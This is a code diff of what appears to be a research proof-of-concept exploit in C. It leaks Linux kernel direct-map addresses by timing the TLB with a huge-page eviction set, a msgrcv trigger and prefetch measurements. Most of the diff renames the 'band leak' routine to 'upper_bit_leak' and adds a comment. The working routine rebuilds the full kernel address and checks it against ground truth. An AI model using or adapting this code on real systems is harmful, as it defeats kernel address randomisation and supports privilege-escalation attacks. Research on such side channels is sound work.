@@ -536,29 +536,29 @@ static void report_results(int num_candidates, const int *candidate_slots, const
            on_page ? "✓" : "(off not slab-aligned?!)");
 }
 
-// ── BAND LEAK (upper bits VA[35:32]) ─────────────────────────────────────────
-//   For the VA[31:12](lo) given by way-pred, discriminate the 16 band candidates
+// ── UPPER_BIT_LEAK (VA[35:32]) ──────────────────────────────────────────────
+//   For the VA[31:12](lo) given by whiplash, discriminate the 16 4GB-band candidates
 //   with a THP 2MB eviction-set + msgrcv(target queue) trigger + prefetcht0 hit/miss.
-//   Only the correct band shows a low median.
+//   No threshold: argmin over the 16 medians — only the correct band is a TLB hit.
 #include <sys/mman.h>
 #define DMAP_BASE   0xffff888000000000UL
-#define BAND_GB4    0x100000000UL
-#define BAND_NEV    24
-#define BAND_STEP   (1UL << 28)          // 256MB: keeps VA[27:21] fixed while giving distinct pages
+#define UBL_GB4    0x100000000UL
+#define UBL_NEV    24
+#define UBL_STEP   (1UL << 28)          // 256MB: keeps VA[27:21] fixed while giving distinct pages
 #ifndef MADV_HUGEPAGE
 #define MADV_HUGEPAGE 14
 #endif
 
-static int leak_band(int qtrig, unsigned long lo)   // lo = VA[31:12] (page-aligned low32)
+static int upper_bit_leak(int qtrig, unsigned long lo)   // lo = VA[31:12] (page-aligned low32)
 {
-    static char *ev[BAND_NEV];
+    static char *ev[UBL_NEV];
     unsigned set = (unsigned)((lo >> 21) & 0x7f);    // object's 2MB TLB set (shared by L1 & L2)
     unsigned long eb = 0x10000000000UL | ((unsigned long)set << 21);
-    for (int i = 0; i < BAND_NEV; i++) {             // THP anonymous 2MB evict-set (unprivileged)
-        void *p = mmap((void *)(eb + (unsigned long)i * BAND_STEP), 1 << 21,
+    for (int i = 0; i < UBL_NEV; i++) {             // THP anonymous 2MB evict-set (unprivileged)
+        void *p = mmap((void *)(eb + (unsigned long)i * UBL_STEP), 1 << 21,
                        PROT_READ | PROT_WRITE,
                        MAP_PRIVATE | MAP_ANONYMOUS | MAP_FIXED_NOREPLACE, -1, 0);
-        if (p == MAP_FAILED) { fprintf(stderr, "band: THP mmap fail @%d\n", i); return -1; }
+        if (p == MAP_FAILED) { fprintf(stderr, "upper_bit_leak: THP mmap fail @%d\n", i); return -1; }
         madvise(p, 1 << 21, MADV_HUGEPAGE);
         memset(p, 1, 1 << 21);                       // touch -> back it with a 2MB THP page
         ev[i] = p;
@@ -568,9 +568,9 @@ static int leak_band(int qtrig, unsigned long lo)   // lo = VA[31:12] (page-alig
     struct msg_buf rb;
     int best = -1; uint64_t bm = ~0UL;
     for (int b = 0; b < 16; b++) {
-        uintptr_t c = g_base + (uint64_t)b * BAND_GB4 + lo;
+        uintptr_t c = g_base + (uint64_t)b * UBL_GB4 + lo;
         for (int i = 0; i < N; i++) {
-            for (int j = 0; j < BAND_NEV; j++) (void)*(volatile char *)ev[j];   // EVICT 2MB set
+            for (int j = 0; j < UBL_NEV; j++) (void)*(volatile char *)ev[j];   // EVICT 2MB set
             _mm_mfence();
             msgrcv(qtrig, &rb, MSG_PAYLOAD_SIZE, 0, MSG_COPY | IPC_NOWAIT);      // TRIGGER (obj access)
             uint64_t s, e;
@@ -583,7 +583,7 @@ static int leak_band(int qtrig, unsigned long lo)   // lo = VA[31:12] (page-alig
         uint64_t md = buf[N / 2];
         if (md < bm) { bm = md; best = b; }
     }
-    for (int i = 0; i < BAND_NEV; i++) munmap(ev[i], 1 << 21);
+    for (int i = 0; i < UBL_NEV; i++) munmap(ev[i], 1 << 21);
     free(buf);
     return best;
 }
@@ -650,6 +650,8 @@ int main(int argc, char **argv)
     phase1_scan(q0, q1, qC, 0, d0, d1);
     int num_candidates = find_candidates(d0, d1, candidate_slots);
 
+    /* if attacker detects if target page is not in 2MB mapped region, */
+    /* since 4KB, 1GB requires full VA[31:12] alias, num_candidates should be = 0 */
     if (num_candidates == 0) {
         int n_skip = phase1_scan(q0, q1, qC, 1, d0, d1);
         if (n_skip && VB)
@@ -693,7 +695,7 @@ int main(int argc, char **argv)
     report_results(num_candidates, candidate_slots, candidate_subpages,
                    d0, d1, dpm_base, msg0_addr, control_addr, msg0_pagesize);
 
-    // ── upper-bits (band) leak + one-line RESULT summary ──
+    // ── upper_bit_leak (VA[35:32]) + one-line RESULT summary ──
     const char *pz = msg0_pagesize == (1UL<<30) ? "1G" :
                      msg0_pagesize == (1UL<<21) ? "2M" :
                      msg0_pagesize == (1UL<<12) ? "4K" : "?";
@@ -712,9 +714,9 @@ int main(int argc, char **argv)
         unsigned long partial = (((unsigned long)candidate_slots[0] << 21)
                                | ((unsigned long)candidate_subpages[0] << 12)) & 0xFFFFFFFFUL;
         if (g_base_given) {
-            // DPM base known -> band leak -> reconstruct full -> compare with GT
-            int band = leak_band(q0, partial);
-            unsigned long full = g_base + (unsigned long)(band < 0 ? 0 : band) * BAND_GB4 + partial;
+            // DPM base known -> upper_bit_leak -> reconstruct full -> compare with GT
+            int upper_bits = upper_bit_leak(q0, partial);
+            unsigned long full = g_base + (unsigned long)(upper_bits < 0 ? 0 : upper_bits) * UBL_GB4 + partial;
             printf("RESULT pagesize=%s stage=3 leaked=0x%012lx gt=0x%012lx %s\n",
                    pz, full, gt_full, (full == gt_full) ? "MATCH" : "MISMATCH");
         } else {
